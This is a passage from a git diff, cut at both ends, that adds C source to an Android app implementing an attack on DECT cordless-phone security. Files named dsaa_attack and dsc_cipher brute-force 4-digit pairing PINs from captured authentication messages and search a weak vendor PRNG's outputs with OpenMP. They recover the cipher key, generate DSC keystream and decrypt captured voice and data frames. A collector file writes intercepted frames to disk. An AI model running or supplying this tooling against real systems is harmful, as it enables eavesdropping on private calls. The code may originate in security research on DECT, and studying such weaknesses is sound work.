++    uint8_t k_pin[16];
++    ac_to_k(ac, ac_len, k_pin);
++
++    /* Step 1: A21(K_pin, RS_pairing) -> UAK (128-bit) */
++    uint8_t uak[16];
++    uint8_t dummy_dck[8];
++    dsaa_calc(k_pin, rs_pairing, uak, dummy_dck);
++    (void)dummy_dck;
++
++    /* Step 2: A11(UAK, RS_auth) -> KS (128-bit) */
++    uint8_t ks[16];
++    dsaa_calc(uak, auth->rs, ks, dummy_dck);
++
++    /* Step 3: A12(KS, RAND_F) -> RES1 (32-bit) + DCK (64-bit) */
++    uint8_t res1_calc[16];
++    uint8_t dck_calc[8];
++    dsaa_calc(ks, auth->rand_f, res1_calc, dck_calc);
++
++    if (memcmp(res1_calc, auth->res1, 4) != 0) {
++        return false;
++    }
++
++    if (dck_out) memcpy(dck_out, dck_calc, DSC_KEY_BYTES);
++    if (ck_out)  dsc_dck_to_ck(dck_calc, ck_out);
++    return true;
++}
++
++bool dsaa_search_4digit_pin(const uint8_t rs_pairing[8],
++                            const dsaa_auth_capture_t *auth,
++                            char pin_out[5],
++                            uint8_t ck_out[DSC_KEY_BYTES]) {
++    if (!rs_pairing || !auth) return false;
++    uint8_t ac[16];
++    memset(ac, 0, sizeof(ac));
++
++    for (int pin = 0; pin < 10000; pin++) {
++        char buf[8];
++        snprintf(buf, sizeof(buf), "%04d", pin);
++        memcpy(ac, buf, 4);
++        if (dsaa_verify_ac_candidate(ac, 4, rs_pairing, auth, NULL, ck_out)) {
++            if (pin_out) memcpy(pin_out, buf, 5);
++            return true;
++        }
++    }
++    return false;
++}
++
++void dsaa_vendor_a_prng(uint8_t xorval, uint16_t counter, uint8_t out[8]) {
++    for (int i = 0; i < 8; i++) {
++        out[i] = (uint8_t)(((counter >> i) & 0xFFu) ^ xorval);
++    }
++}
++
++bool dsaa_is_vendor_a_prng_output(const uint8_t val[8],
++                                  uint8_t *xorval_out,
++                                  uint16_t *counter_out) {
++    if (!val) return false;
++    for (uint32_t xv = 0; xv < 256u; xv++) {
++        uint8_t b0 = (uint8_t)(val[0] ^ xv);
++        uint8_t b7 = (uint8_t)(val[7] ^ xv);
++        uint16_t cnt = (uint16_t)b0 | (uint16_t)((b7 & 0xFEu) << 7);
++        uint8_t test[8];
++        dsaa_vendor_a_prng((uint8_t)xv, cnt, test);
++        if (memcmp(test, val, 8) == 0) {
++            if (xorval_out)  *xorval_out  = (uint8_t)xv;
++            if (counter_out) *counter_out = cnt;
++            return true;
++        }
++    }
++    return false;
++}
++
++bool dsaa_search_vendor_a_prng(const uint8_t *ac,
++                               size_t ac_len,
++                               const dsaa_auth_capture_t *auth,
++                               uint8_t ck_out[DSC_KEY_BYTES],
++                               uint8_t *xorval_out,
++                               uint16_t *counter_out) {
++    if (!ac || ac_len == 0 || !auth || !ck_out) return false;
++    uint8_t ac_pad[16];
++    memset(ac_pad, 0, sizeof(ac_pad));
++    size_t copy_len = (ac_len > 16) ? 16 : ac_len;
++    memcpy(ac_pad, ac, copy_len);
++
++    volatile int found = 0;
++    uint8_t  res_ck[DSC_KEY_BYTES] = {0};
++    uint8_t  res_xv = 0;
++    uint16_t res_cnt = 0;
++
++    #pragma omp parallel for schedule(dynamic, 1)
++    for (int xv = 0; xv < 256; xv++) {
++        int lf = 0;
++        #pragma omp atomic read
++        lf = found;
++        if (lf) continue;
++
++        for (uint32_t cnt = 0; cnt < 65536u; cnt++) {
++            if ((cnt & 0x3FFu) == 0u) {
++                #pragma omp atomic read
++                lf = found;
++                if (lf) break;
++            }
++            uint8_t rs_pair[8];
++            uint8_t cand_ck[DSC_KEY_BYTES];
++            dsaa_vendor_a_prng((uint8_t)xv, (uint16_t)cnt, rs_pair);
++            if (dsaa_verify_ac_candidate(ac_pad, copy_len, rs_pair, auth, NULL, cand_ck)) {
++                #pragma omp critical
++                {
++                    if (!found) {
++                        memcpy(res_ck, cand_ck, DSC_KEY_BYTES);
++                        res_xv  = (uint8_t)xv;
++                        res_cnt = (uint16_t)cnt;
++                        found   = 1;
++                    }
++                }
++                break;
++            }
++        }
++    }
++
++    if (found) {
++        memcpy(ck_out, res_ck, DSC_KEY_BYTES);
++        if (xorval_out)  *xorval_out  = res_xv;
++        if (counter_out) *counter_out = res_cnt;
++        return true;
++    }
++    return false;
++}
++
++bool dsaa_search_combo_pin_prng(const dsaa_auth_capture_t *auth,
++                                int pin_min,
++                                int pin_max,
++                                char pin_out[5],
++                                uint8_t ck_out[DSC_KEY_BYTES],
++                                uint8_t *xorval_out,
++                                uint16_t *counter_out) {
++    if (!auth || !ck_out) return false;
++    if (pin_min < 0) pin_min = 0;
++    if (pin_max > 9999) pin_max = 9999;
++    if (pin_min > pin_max) return false;
++
++    for (int pin = pin_min; pin <= pin_max; pin++) {
++        char buf[8];
++        snprintf(buf, sizeof(buf), "%04d", pin);
++        uint8_t xv = 0;
++        uint16_t cnt = 0;
++        if (dsaa_search_vendor_a_prng((const uint8_t *)buf, 4, auth, ck_out, &xv, &cnt)) {
++            if (pin_out) memcpy(pin_out, buf, 5);
++            if (xorval_out)  *xorval_out  = xv;
++            if (counter_out) *counter_out = cnt;
++            return true;
++        }
++    }
++    return false;
++}
+diff --git a/android_new/android/app/src/main/cpp/dsaa_attack.h b/android/app/src/main/cpp/dsaa_attack.h
+new file mode 100644
+index 0000000..80e5ef9
+--- /dev/null
++++ b/android/app/src/main/cpp/dsaa_attack.h
+@@ -0,0 +1,67 @@
++#ifndef DSAA_ATTACK_H
++#define DSAA_ATTACK_H
++
++#include "dsaa.h"
++#include "dsc_cipher.h"
++#include <stdint.h>
++#include <stddef.h>
++#include <stdbool.h>
++
++#ifdef __cplusplus
++extern "C" {
++#endif
++
++typedef struct {
++    uint8_t rs[8];    /* 64-bit random challenge RS from {AUTH-REQUEST} */
++    uint8_t rand_f[8];/* 64-bit RAND_F from {AUTH-REQUEST} */
++    uint8_t res1[4];  /* 32-bit RES1 from {AUTH-REPLY} */
++} dsaa_auth_capture_t;
++
++/* Verify a candidate PIN/AC + pairing RS against a captured authentication */
++bool dsaa_verify_ac_candidate(const uint8_t ac[16],
++                              size_t ac_len,
++                              const uint8_t rs_pairing[8],
++                              const dsaa_auth_capture_t *auth,
++                              uint8_t dck_out[DSC_KEY_BYTES],
++                              uint8_t ck_out[DSC_KEY_BYTES]);
++
++/* Brute-force 4-digit numeric PINs ("0000".."9999") given RS_pairing + auth */
++bool dsaa_search_4digit_pin(const uint8_t rs_pairing[8],
++                            const dsaa_auth_capture_t *auth,
++                            char pin_out[5],
++                            uint8_t ck_out[DSC_KEY_BYTES]);
++
++/* Weak vendor_A_PRNG (documented in DECT security thesis, Algorithm 12):
++ * out[i] = ((counter >> i) & 0xFF) ^ xorval */
++void dsaa_vendor_a_prng(uint8_t xorval, uint16_t counter, uint8_t out[8]);
++
++/* Fast O(256) pre-check: test if a captured 64-bit RAND_F or RS could have been
++ * generated by vendor_A_PRNG, optionally returning recovered (xorval, counter). */
++bool dsaa_is_vendor_a_prng_output(const uint8_t val[8],
++                                  uint8_t *xorval_out,
++                                  uint16_t *counter_out);
++
++/* Exhaustively search all unique vendor_A_PRNG outputs (2^22..2^24) for a
++ * given PIN/AC against a captured authentication (A21 -> A11 -> A12). */
++bool dsaa_search_vendor_a_prng(const uint8_t *ac,
++                               size_t ac_len,
++                               const dsaa_auth_capture_t *auth,
++                               uint8_t ck_out[DSC_KEY_BYTES],
++                               uint8_t *xorval_out,
++                               uint16_t *counter_out);
++
++/* Combined OpenMP-accelerated sweep: 4-digit PIN range [pin_min..pin_max]
++ * crossed with all 2^24 vendor_A_PRNG pairing RS candidates. */
++bool dsaa_search_combo_pin_prng(const dsaa_auth_capture_t *auth,
++                                int pin_min,
++                                int pin_max,
++                                char pin_out[5],
++                                uint8_t ck_out[DSC_KEY_BYTES],
++                                uint8_t *xorval_out,
++                                uint16_t *counter_out);
++
++#ifdef __cplusplus
++}
++#endif
++
++#endif /* DSAA_ATTACK_H */
+diff --git a/android_new/android/app/src/main/cpp/dsc_cipher.c b/android/app/src/main/cpp/dsc_cipher.c
+new file mode 100644
+index 0000000..f43c587
+--- /dev/null
++++ b/android/app/src/main/cpp/dsc_cipher.c
+@@ -0,0 +1,235 @@
++#include "dsc_cipher.h"
++#include <string.h>
++
++/* LFSR lengths and feedback polynomials (Galois configuration) */
++#define R1_LEN 17
++#define R2_LEN 19
++#define R3_LEN 21
++#define R4_LEN 23
++
++#define R1_MASK 0x010020u /* Taps: 5, 16 */
++#define R2_MASK 0x04100Cu /* Taps: 2, 3, 12, 18 */
++#define R3_MASK 0x100002u /* Taps: 1, 20 */
++#define R4_MASK 0x400100u /* Taps: 8, 22 */
++
++/* Clock control bit positions */
++#define R1_CLKBIT    8
++#define R2_CLKBIT    9
++#define R3_CLKBIT    10
++#define R1_R4_CLKBIT 0
++#define R2_R4_CLKBIT 1
++#define R3_R4_CLKBIT 2
++
++#define TESTBIT(R, n) (((R) & (1u << (n))) != 0u)
++
++static inline uint32_t dsc_clock(uint32_t lfsr, uint32_t mask) {
++    return (lfsr >> 1) ^ ((uint32_t)(-(int32_t)(lfsr & 1u)) & mask);
++}
++
++static inline uint32_t dsc_combine(uint32_t c, uint32_t r1, uint32_t r2, uint32_t r3) {
++    uint32_t x10 = r1 & 1u;
++    uint32_t x11 = (r1 >> 1) & 1u;
++    uint32_t x20 = r2 & 1u;
++    uint32_t x21 = (r2 >> 1) & 1u;
++    uint32_t x30 = r3 & 1u;
++    uint32_t x31 = (r3 >> 1) & 1u;
++
++    return ((x11 & x10 & c) ^ (x20 & x11 & x10) ^ (x21 & x10 & c) ^ (x21 & x20 & x10) ^
++            (x30 & x10 & c) ^ (x30 & x20 & x10) ^ (x11 & c) ^ (x11 & x10) ^ (x20 & x11) ^
++            (x30 & c) ^ (x31 & c) ^ (x31 & x10) ^ x21 ^ x31);
++}
++
++void dsc_init(dsc_context_t *ctx) {
++    if (!ctx) return;
++    memset(ctx, 0, sizeof(*ctx));
++}
++
++void dsc_dck_to_ck(const uint8_t dck[DSC_KEY_BYTES], uint8_t ck[DSC_KEY_BYTES]) {
++    /* ETSI EN 300 175-7, Table L.10: reverse byte order for classic DSC */
++    for (int i = 0; i < DSC_KEY_BYTES; i++) {
++        ck[i] = dck[DSC_KEY_BYTES - 1 - i];
++    }
++}
++
++void dsc_set_key(dsc_context_t *ctx, const uint8_t ck[DSC_KEY_BYTES]) {
++    if (!ctx || !ck) return;
++    memcpy(ctx->ck, ck, DSC_KEY_BYTES);
++    ctx->has_key = true;
++}
++
++uint64_t dsc_build_iv_basic(uint8_t frame_num, uint32_t multiframe_num) {
++    /* IV[0..3] = frame_num, IV[4..27] = multiframe_num, IV[28..34] = 0 */
++    uint64_t iv = ((uint64_t)(frame_num & 0x0Fu)) |
++                  (((uint64_t)(multiframe_num & 0xFFFFFFu)) << 4);
++    return iv & 0x7FFFFFFFFULL;
++}
++
++uint64_t dsc_build_iv_advanced(uint8_t frame_num, uint32_t multiframe_num, uint8_t lbn) {
++    /* IV[28..31] = LBN* = 15 - LBN */
++    uint64_t lbn_star = (uint64_t)((15u - (lbn & 0x0Fu)) & 0x0Fu);
++    uint64_t iv = dsc_build_iv_basic(frame_num, multiframe_num) | (lbn_star << 28);
++    return iv & 0x7FFFFFFFFULL;
++}
++
++void dsc_keystream_len(const uint8_t ck[DSC_KEY_BYTES],
++                       uint64_t iv,
++                       uint8_t *output,
++                       size_t len_bytes) {
++    uint8_t input[16];
++    uint32_t R1 = 0, R2 = 0, R3 = 0, R4 = 0, COMB = 0;
++
++    if (!output || len_bytes == 0) return;
++    memset(output, 0, len_bytes);
++
++    /* Z(IV) || CK: 35-bit IV zero-extended to 64 bits */
++    iv &= 0x7FFFFFFFFULL;
++    for (int i = 0; i < 8; i++) {
++        input[i]     = (uint8_t)((iv >> (i * 8)) & 0xFFu);
++        input[i + 8] = ck[i];
++    }
++
++    /* 128 clocks to load Z(IV) || CK */
++    for (int i = 0; i < 128; i++) {
++        uint32_t keybit = (input[i / 8] >> (i & 7)) & 1u;
++        R1 = dsc_clock(R1, R1_MASK) ^ (keybit << (R1_LEN - 1));
++        R2 = dsc_clock(R2, R2_MASK) ^ (keybit << (R2_LEN - 1));
++        R3 = dsc_clock(R3, R3_MASK) ^ (keybit << (R3_LEN - 1));
++        R4 = dsc_clock(R4, R4_MASK) ^ (keybit << (R4_LEN - 1));
++    }
++
++    size_t total_bits = 40u + (len_bytes * 8u);
++    for (size_t i = 0; i < total_bits; i++) {
++        /* All-zero check after 11 pre-ciphering rounds */
++        if (i == 11u) {
++            if (!R1) R1 ^= (1u << (R1_LEN - 1));
++            if (!R2) R2 ^= (1u << (R2_LEN - 1));
++            if (!R3) R3 ^= (1u << (R3_LEN - 1));
++            if (!R4) R4 ^= (1u << (R4_LEN - 1));
++        }
++
++        uint32_t N1 = R1;
++        uint32_t N2 = R2;
++        uint32_t N3 = R3;
++
++        COMB = dsc_combine(COMB, R1, R2, R3);
++
++        if (TESTBIT(R2, R2_CLKBIT) ^ TESTBIT(R3, R3_CLKBIT) ^ TESTBIT(R4, R1_R4_CLKBIT))
++            N1 = dsc_clock(R1, R1_MASK);
++        if (TESTBIT(R1, R1_CLKBIT) ^ TESTBIT(R3, R3_CLKBIT) ^ TESTBIT(R4, R2_R4_CLKBIT))
++            N2 = dsc_clock(R2, R2_MASK);
++        if (TESTBIT(R1, R1_CLKBIT) ^ TESTBIT(R2, R2_CLKBIT) ^ TESTBIT(R4, R3_R4_CLKBIT))
++            N3 = dsc_clock(R3, R3_MASK);
++
++        R1 = dsc_clock(dsc_clock(N1, R1_MASK), R1_MASK);
++        R2 = dsc_clock(dsc_clock(N2, R2_MASK), R2_MASK);
++        R3 = dsc_clock(dsc_clock(N3, R3_MASK), R3_MASK);
++        R4 = dsc_clock(dsc_clock(dsc_clock(R4, R4_MASK), R4_MASK), R4_MASK);
++
++        if (i >= 40u) {
++            size_t b = i - 40u;
++            output[b / 8u] |= (uint8_t)(COMB << (7u - (b & 7u)));
++        }
++    }
++}
++
++void dsc_keystream(const uint8_t ck[DSC_KEY_BYTES],
++                   uint64_t iv,
++                   uint8_t output[DSC_KEYSTREAM_BYTES]) {
++    dsc_keystream_len(ck, iv, output, DSC_KEYSTREAM_BYTES);
++}
++
++void dsc_keystream_d80(const uint8_t ck[DSC_KEY_BYTES],
++                       uint64_t iv,
++                       uint8_t output[DSC_D80_KEYSTREAM_BYTES]) {
++    dsc_keystream_len(ck, iv, output, DSC_D80_KEYSTREAM_BYTES);
++}
++
++void dsc_decrypt_bfield_unprotected(const uint8_t keystream[DSC_KEYSTREAM_BYTES],
++                                    dsc_direction_t dir,
++                                    const uint8_t cipher_b[DSC_BFIELD_BYTES],
++                                    uint8_t plain_b[DSC_BFIELD_BYTES]) {
++    size_t offset = (dir == DSC_DIR_PP_TO_FP ? DSC_SEG_BYTES : 0u) + DSC_AFIELD_TAIL_BYTES;
++    for (size_t i = 0; i < DSC_BFIELD_BYTES; i++) {
++        plain_b[i] = cipher_b[i] ^ keystream[offset + i];
++    }
++}
++
++void dsc_decrypt_bfield_protected_single(const uint8_t keystream[DSC_KEYSTREAM_BYTES],
++                                         dsc_direction_t dir,
++                                         const uint8_t cipher_b[DSC_BFIELD_BYTES],
++                                         uint8_t plain_b[DSC_BFIELD_BYTES]) {
++    size_t offset = (dir == DSC_DIR_PP_TO_FP ? DSC_SEG_BYTES : 0u) + DSC_AFIELD_TAIL_BYTES;
++    for (size_t i = 0; i < DSC_BFIELD_SINGLE_DATA_BYTES; i++) {
++        plain_b[i] = cipher_b[i] ^ keystream[offset + i];
++    }
++    /* Last 2 bytes (RB0-CRC) remain unencrypted */
++    plain_b[38] = cipher_b[38];
++    plain_b[39] = cipher_b[39];
++}
++
++void dsc_decrypt_bfield_protected_multi(const uint8_t keystream[DSC_KEYSTREAM_BYTES],
++                                        dsc_direction_t dir,
++                                        const uint8_t cipher_b[DSC_BFIELD_BYTES],
++                                        uint8_t plain_b[DSC_BFIELD_BYTES]) {
++    size_t base = (dir == DSC_DIR_PP_TO_FP ? DSC_SEG_BYTES : 0u) + DSC_AFIELD_TAIL_BYTES;
++    for (size_t sf = 0; sf < DSC_SUBFIELD_COUNT; sf++) {
++        size_t pos = sf * DSC_SUBFIELD_STRIDE_BYTES;
++        for (size_t i = 0; i < DSC_SUBFIELD_DATA_BYTES; i++) {
++            plain_b[pos + i] = cipher_b[pos + i] ^ keystream[base + pos + i];
++        }
++        /* 2 bytes RBj-CRC per subfield remain unencrypted */
++        plain_b[pos + 8] = cipher_b[pos + 8];
++        plain_b[pos + 9] = cipher_b[pos + 9];
++    }
++}
++
++void dsc_decrypt_d80_bfield_unprotected(const uint8_t keystream[DSC_D80_KEYSTREAM_BYTES],
++                                        dsc_direction_t dir,
++                                        const uint8_t cipher_b[DSC_D80_BFIELD_BYTES],
++                                        uint8_t plain_b[DSC_D80_BFIELD_BYTES]) {
++    size_t offset = (dir == DSC_DIR_PP_TO_FP ? DSC_D80_SEG_BYTES : 0u) + DSC_AFIELD_TAIL_BYTES;
++    for (size_t i = 0; i < DSC_D80_BFIELD_BYTES; i++) {
++        plain_b[i] = cipher_b[i] ^ keystream[offset + i];
++    }
++}
++
++void dsc_decrypt_d80_bfield_protected_single(const uint8_t keystream[DSC_D80_KEYSTREAM_BYTES],
++                                             dsc_direction_t dir,
++                                             const uint8_t cipher_b[DSC_D80_BFIELD_BYTES],
++                                             uint8_t plain_b[DSC_D80_BFIELD_BYTES]) {
++    size_t offset = (dir == DSC_DIR_PP_TO_FP ? DSC_D80_SEG_BYTES : 0u) + DSC_AFIELD_TAIL_BYTES;
++    for (size_t i = 0; i < DSC_D80_BFIELD_SINGLE_DATA_BYTES; i++) {
++        plain_b[i] = cipher_b[i] ^ keystream[offset + i];
++    }
++    /* Last 4 bytes (RB0-CRC for D80) remain unencrypted */
++    for (size_t i = DSC_D80_BFIELD_SINGLE_DATA_BYTES; i < DSC_D80_BFIELD_BYTES; i++) {
++        plain_b[i] = cipher_b[i];
++    }
++}
++
++void dsc_decrypt_d80_bfield_protected_multi(const uint8_t keystream[DSC_D80_KEYSTREAM_BYTES],
++                                            dsc_direction_t dir,
++                                            const uint8_t cipher_b[DSC_D80_BFIELD_BYTES],
++                                            uint8_t plain_b[DSC_D80_BFIELD_BYTES]) {
++    size_t base = (dir == DSC_DIR_PP_TO_FP ? DSC_D80_SEG_BYTES : 0u) + DSC_AFIELD_TAIL_BYTES;
++    for (size_t sf = 0; sf < DSC_D80_SUBFIELD_COUNT; sf++) {
++        size_t pos = sf * DSC_SUBFIELD_STRIDE_BYTES;
++        for (size_t i = 0; i < DSC_SUBFIELD_DATA_BYTES; i++) {
++            plain_b[pos + i] = cipher_b[pos + i] ^ keystream[base + pos + i];
++        }
++        /* 2 bytes RBj-CRC per subfield remain unencrypted */
++        plain_b[pos + 8] = cipher_b[pos + 8];
++        plain_b[pos + 9] = cipher_b[pos + 9];
++    }
++}
++
++void dsc_decrypt_afield_ct(const uint8_t *keystream,
++                           size_t seg_bytes,
++                           dsc_direction_t dir,
++                           const uint8_t cipher_t[DSC_AFIELD_TAIL_BYTES],
++                           uint8_t plain_t[DSC_AFIELD_TAIL_BYTES]) {
++    size_t offset = (dir == DSC_DIR_PP_TO_FP ? seg_bytes : 0u);
++    for (size_t i = 0; i < DSC_AFIELD_TAIL_BYTES; i++) {
++        plain_t[i] = cipher_t[i] ^ keystream[offset + i];
++    }
++}
+diff --git a/android_new/android/app/src/main/cpp/dsc_cipher.h b/android/app/src/main/cpp/dsc_cipher.h
+new file mode 100644
+index 0000000..a7602ef
+--- /dev/null
++++ b/android/app/src/main/cpp/dsc_cipher.h
+@@ -0,0 +1,117 @@
++#ifndef DSC_CIPHER_H
++#define DSC_CIPHER_H
++
++#include <stdint.h>
++#include <stddef.h>
++#include <stdbool.h>
++
++#ifdef __cplusplus
++extern "C" {
++#endif
++
++#define DSC_KEY_BYTES                8   /* 64-Bit Cipher Key (CK) */
++#define DSC_KEYSTREAM_BYTES          90  /* 720 Bits: 360 Bits FP->PP + 360 Bits PP->FP */
++#define DSC_SEG_BYTES                45  /* 360 Bits per direction (D32) */
++#define DSC_AFIELD_TAIL_BYTES        5   /* 40 Bits (KSS 0..39) */
++#define DSC_BFIELD_BYTES             40  /* 320 Bits unprotected B-field (KSS 40..359) */
++#define DSC_BFIELD_SINGLE_DATA_BYTES 38  /* 304 Bit payload + 2 Byte RB0-CRC */
++#define DSC_SUBFIELD_COUNT           4   /* B0..B3 */
++#define DSC_SUBFIELD_STRIDE_BYTES    10  /* 8 Byte data + 2 Byte RBj-CRC */
++#define DSC_SUBFIELD_DATA_BYTES      8   /* 64 Bit data per subfield */
++
++/* Double-Slot (D80) definitions per ETSI EN 300 175-7 Clause 6.4.9 */
++#define DSC_D80_KEYSTREAM_BYTES          210 /* 1680 Bits: 840 Bits FP->PP + 840 Bits PP->FP */
++#define DSC_D80_SEG_BYTES                105 /* 840 Bits per direction */
++#define DSC_D80_BFIELD_BYTES             100 /* 800 Bits unprotected B-field */
++#define DSC_D80_BFIELD_SINGLE_DATA_BYTES 96  /* 768 Bit payload + 4 Byte RB0-CRC */
++#define DSC_D80_SUBFIELD_COUNT           10  /* B0..B9 */
++
++typedef enum {
++    DSC_DIR_FP_TO_PP = 0, /* Downlink (Slots 0..11)  -> cs0..cs359   */
++    DSC_DIR_PP_TO_FP = 1  /* Uplink   (Slots 12..23) -> cs360..cs719 */
++} dsc_direction_t;
++
++typedef struct {
++    uint8_t  ck[DSC_KEY_BYTES];
++    bool     has_key;
++    bool     cipher_active;
++    uint32_t multiframe_num; /* 24-Bit Multiframe number from Q-channel */
++} dsc_context_t;
++
++/* Initialize DSC context */
++void dsc_init(dsc_context_t *ctx);
++
++/* Convert a 64-bit DCK (from DSAA/DSAA2) to CK (reversed byte order per ETSI EN 300 175-7 Table L.10) */
++void dsc_dck_to_ck(const uint8_t dck[DSC_KEY_BYTES], uint8_t ck[DSC_KEY_BYTES]);
++
++/* Set the 64-bit Cipher Key (CK) directly */
++void dsc_set_key(dsc_context_t *ctx, const uint8_t ck[DSC_KEY_BYTES]);
++
++/* Build 35-bit IV for Basic Connections (frame 0..15, multiframe 24-bit) */
++uint64_t dsc_build_iv_basic(uint8_t frame_num, uint32_t multiframe_num);
++
++/* Build 35-bit IV for Advanced Connections (incl. 4-bit LBN) */
++uint64_t dsc_build_iv_advanced(uint8_t frame_num, uint32_t multiframe_num, uint8_t lbn);
++
++/* Generate variable-length DSC keystream (e.g. 90 bytes for D32, 210 bytes for D80) */
++void dsc_keystream_len(const uint8_t ck[DSC_KEY_BYTES],
++                       uint64_t iv,
++                       uint8_t *output,
++                       size_t len_bytes);
++
++/* Generate 720-bit (90-byte) DSC keystream for one full-slot (D32) frame */
++void dsc_keystream(const uint8_t ck[DSC_KEY_BYTES],
++                   uint64_t iv,
++                   uint8_t output[DSC_KEYSTREAM_BYTES]);
++
++/* Generate 1680-bit (210-byte) DSC keystream for one double-slot (D80) frame */
++void dsc_keystream_d80(const uint8_t ck[DSC_KEY_BYTES],
++                       uint64_t iv,
++                       uint8_t output[DSC_D80_KEYSTREAM_BYTES]);
++
++/* Decrypt 40-byte (320-bit) B-field in unprotected format */
++void dsc_decrypt_bfield_unprotected(const uint8_t keystream[DSC_KEYSTREAM_BYTES],
++                                    dsc_direction_t dir,
++                                    const uint8_t cipher_b[DSC_BFIELD_BYTES],
++                                    uint8_t plain_b[DSC_BFIELD_BYTES]);
++
++/* Decrypt 40-byte B-field in singlesubfield protected format (leaves RB0 unchanged) */
++void dsc_decrypt_bfield_protected_single(const uint8_t keystream[DSC_KEYSTREAM_BYTES],
++                                         dsc_direction_t dir,
++                                         const uint8_t cipher_b[DSC_BFIELD_BYTES],
++                                         uint8_t plain_b[DSC_BFIELD_BYTES]);
++
++/* Decrypt 40-byte B-field in multisubfield / E-type / E+U format (leaves RB0..RB3 unchanged) */
++void dsc_decrypt_bfield_protected_multi(const uint8_t keystream[DSC_KEYSTREAM_BYTES],
++                                        dsc_direction_t dir,
++                                        const uint8_t cipher_b[DSC_BFIELD_BYTES],
++                                        uint8_t plain_b[DSC_BFIELD_BYTES]);
++
++/* Decrypt 100-byte (800-bit) D80 B-field formats */
++void dsc_decrypt_d80_bfield_unprotected(const uint8_t keystream[DSC_D80_KEYSTREAM_BYTES],
++                                        dsc_direction_t dir,
++                                        const uint8_t cipher_b[DSC_D80_BFIELD_BYTES],
++                                        uint8_t plain_b[DSC_D80_BFIELD_BYTES]);
++
++void dsc_decrypt_d80_bfield_protected_single(const uint8_t keystream[DSC_D80_KEYSTREAM_BYTES],
++                                             dsc_direction_t dir,
++                                             const uint8_t cipher_b[DSC_D80_BFIELD_BYTES],
++                                             uint8_t plain_b[DSC_D80_BFIELD_BYTES]);
++
++void dsc_decrypt_d80_bfield_protected_multi(const uint8_t keystream[DSC_D80_KEYSTREAM_BYTES],
++                                            dsc_direction_t dir,
++                                            const uint8_t cipher_b[DSC_D80_BFIELD_BYTES],
++                                            uint8_t plain_b[DSC_D80_BFIELD_BYTES]);
++
++/* Decrypt 40-bit A-field tail data (only when T is type CT / C-channel) */
++void dsc_decrypt_afield_ct(const uint8_t *keystream,
++                           size_t seg_bytes,
++                           dsc_direction_t dir,
++                           const uint8_t cipher_t[DSC_AFIELD_TAIL_BYTES],
++                           uint8_t plain_t[DSC_AFIELD_TAIL_BYTES]);
++
++#ifdef __cplusplus
++}
++#endif
++
++#endif /* DSC_CIPHER_H */
+diff --git a/android_new/android/app/src/main/cpp/dsc_collector.c b/android/app/src/main/cpp/dsc_collector.c
+new file mode 100644
+index 0000000..3d78261
+--- /dev/null
++++ b/android/app/src/main/cpp/dsc_collector.c
+@@ -0,0 +1,236 @@
++#include "dsc_collector.h"
++#include <string.h>
++
++/* Standard DECT scrambling table (first 31 bytes per frame_num % 8) */
++static const uint8_t k_scrt[8][31] = {
++    {0x3B,0xCD,0x21,0x5D,0x88,0x65,0xBD,0x44,0xEF,0x34,0x85,0x76,0x21,0x96,0xF5,
++     0x13,0xBC,0xD2,0x15,0xD8,0x86,0x5B,0xD4,0x4E,0xF3,0x48,0x57,0x62,0x19,0x6F,0x51},
++    {0x32,0xDE,0xA2,0x77,0x9A,0x42,0xBB,0x10,0xCB,0x7A,0x89,0xDE,0x69,0x0A,0xEC,
++     0x43,0x2D,0xEA,0x27,0x79,0xA4,0x2B,0xB1,0x0C,0xB7,0xA8,0x9D,0xE6,0x90,0xAE,0xC4},
++    {0x2D,0xEA,0x27,0x79,0xA4,0x2B,0xB1,0x0C,0xB7,0xA8,0x9D,0xE6,0x90,0xAE,0xC4,
++     0x32,0xDE,0xA2,0x77,0x9A,0x42,0xBB,0x10,0xCB,0x7A,0x89,0xDE,0x69,0x0A,0xEC,0x43},
++    {0x27,0x79,0xA4,0x2B,0xB1,0x0C,0xB7,0xA8,0x9D,0xE6,0x90,0xAE,0xC4,0x32,0xDE,
++     0xA2,0x77,0x9A,0x42,0xBB,0x10,0xCB,0x7A,0x89,0xDE,0x69,0x0A,0xEC,0x43,0x2D,0xEA},
++    {0x19,0x6F,0x51,0x3B,0xCD,0x21,0x5D,0x88,0x65,0xBD,0x44,0xEF,0x34,0x85,0x76,
++     0x21,0x96,0xF5,0x13,0xBC,0xD2,0x15,0xD8,0x86,0x5B,0xD4,0x4E,0xF3,0x48,0x57,0x62},
++    {0x13,0xBC,0xD2,0x15,0xD8,0x86,0x5B,0xD4,0x4E,0xF3,0x48,0x57,0x62,0x19,0x6F,
++     0x51,0x3B,0xCD,0x21,0x5D,0x88,0x65,0xBD,0x44,0xEF,0x34,0x85,0x76,0x21,0x96,0xF5},
++    {0x0C,0xB7,0xA8,0x9D,0xE6,0x90,0xAE,0xC4,0x32,0xDE,0xA2,0x77,0x9A,0x42,0xBB,
++     0x10,0xCB,0x7A,0x89,0xDE,0x69,0x0A,0xEC,0x43,0x2D,0xEA,0x27,0x79,0xA4,0x2B,0xB1},
++    {0x79,0xA4,0x2B,0xB1,0x0C,0xB7,0xA8,0x9D,0xE6,0x90,0xAE,0xC4,0x32,0xDE,0xA2,
++     0x77,0x9A,0x42,0xBB,0x10,0xCB,0x7A,0x89,0xDE,0x69,0x0A,0xEC,0x43,0x2D,0xEA,0x27},
++};
++
++bool dsc_collector_open(dsc_collector_t *col,
++                        const char *frames_path,
++                        const char *ks_path) {
++    if (!col) return false;
++    memset(col, 0, sizeof(*col));
++    if (frames_path) {
++        col->frames_fp = fopen(frames_path, "wb");
++        if (!col->frames_fp) return false;
++    }
++    if (ks_path) {
++        col->ks_fp = fopen(ks_path, "wb");
++        if (!col->ks_fp) {
++            dsc_collector_close(col);
++            return false;
++        }
++    }
++    return true;
++}
++
++void dsc_collector_close(dsc_collector_t *col) {
++    if (!col) return;
++    if (col->frames_fp) {
++        fclose(col->frames_fp);
++        col->frames_fp = NULL;
++    }
++    if (col->ks_fp) {
++        fclose(col->ks_fp);
++        col->ks_fp = NULL;
++    }
++}
++
++void dsc_collector_write_frame(dsc_collector_t *col,
++                               uint64_t iv,
++                               dsc_direction_t dir,
++                               uint8_t slot,
++                               const uint8_t b_cipher[DSC_BFIELD_BYTES]) {
++    if (!col || !col->frames_fp || !b_cipher) return;
++    dsc_frame_record_t rec;
++    rec.iv   = iv & 0x7FFFFFFFFULL;
++    rec.dir  = (uint8_t)dir;
++    rec.slot = slot;
++    memcpy(rec.b_cipher, b_cipher, DSC_BFIELD_BYTES);
++    fwrite(&rec, sizeof(rec), 1, col->frames_fp);
++    col->frame_count++;
++}
++
++void dsc_collector_write_ks(dsc_collector_t *col,
++                            uint64_t iv,
++                            dsc_direction_t dir,
